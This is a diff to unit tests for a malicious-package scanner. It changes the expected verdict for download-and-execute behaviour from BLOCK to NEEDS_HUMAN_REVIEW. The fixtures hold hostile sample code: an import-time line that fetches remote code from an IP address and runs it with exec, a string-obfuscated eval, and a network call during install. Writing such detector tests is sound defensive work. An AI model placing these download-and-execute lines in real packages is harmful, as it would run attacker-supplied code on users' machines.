@@ -486,18 +486,19 @@ class Verdict(unittest.TestCase):
         f = se.ScanFeatures(name="pkg", version="1.0")
         return se.scan_files(py_package(files, sdist), f)
 
-    def test_block_and_review(self):
+    def test_review_never_block(self):
         v = self.scan({"pkg/__init__.py": "import requests\nexec(requests.get('https://198.51.100.7/p').text)\n"})
-        self.assertEqual(v.verdict, "BLOCK")
-        self.assertTrue(v.features.behavior_block)
+        self.assertEqual(v.verdict, "NEEDS_HUMAN_REVIEW")              # a behavior never blocks, even at import
+        self.assertTrue(v.features.behavior_review)
+        self.assertIn("download_exec@import", v.features.verdict_rules)
         self.assertTrue(any("behavior check: " in r and "downloaded" in r.lower() for r in v.reasons), v.reasons)
         ev = next(e for e in v.features.evidence if e["rule"] == "download_exec")
-        self.assertEqual((ev["phase"], ev["action"], ev["file"]), ("import", "block", "pkg/__init__.py"))
+        self.assertEqual((ev["phase"], ev["action"], ev["file"]), ("import", "review", "pkg/__init__.py"))
         v = self.scan({"pkg/__init__.py": "import builtins\ngetattr(builtins, 'ev' + 'al')('1 + 1')\n"})
-        self.assertTrue(v.features.behavior_review and not v.features.behavior_block)
+        self.assertTrue(v.features.behavior_review)
         self.assertNotEqual(v.verdict, "ALLOW")
         v = self.scan({"pkg/__init__.py": "import os\ndef f():\n    print(os.getcwd())\n"})
-        self.assertFalse(v.features.behavior_block or v.features.behavior_review)
+        self.assertFalse(v.features.behavior_review)
 
     def test_report_names_the_fact(self):
         import review_report
@@ -590,7 +591,8 @@ class SetupCommands(unittest.TestCase):
             src = self.BUILD.replace("        build_ext.run(self)\n", line + "        build_ext.run(self)\n")
             v = self.scan(src)
             self.assertNotEqual(v.verdict, "ALLOW", why)
-            self.assertTrue(v.verdict == "BLOCK" or "install_hook_with_keywords" in v.features.verdict_rules, why)
+            self.assertTrue(any(r.endswith("@install") for r in v.features.verdict_rules)
+                            or "install_hook_with_keywords" in v.features.verdict_rules, why)
         v = self.scan(self.BUILD + "import urllib.request\nurllib.request.urlopen('http://198.51.100.7/x')\n")
         self.assertGreater(v.features.setup_keyword_total, 0)             # network at install: keywords all count
         self.assertNotEqual(v.verdict, "ALLOW")
@@ -602,7 +604,8 @@ class SetupCommands(unittest.TestCase):
                "setup(name='pkg', cmdclass={'install': I})\n")
         v = self.scan(src)
         self.assertTrue(v.features.has_install_hook)
-        self.assertEqual(v.verdict, "BLOCK", v.reasons)
+        self.assertEqual(v.verdict, "NEEDS_HUMAN_REVIEW", v.reasons)
+        self.assertIn("download_exec@install", v.features.verdict_rules)
 
 
 # ------------------------------------------------------------------------------------------------ JavaScript (guard/behavior/js.py)
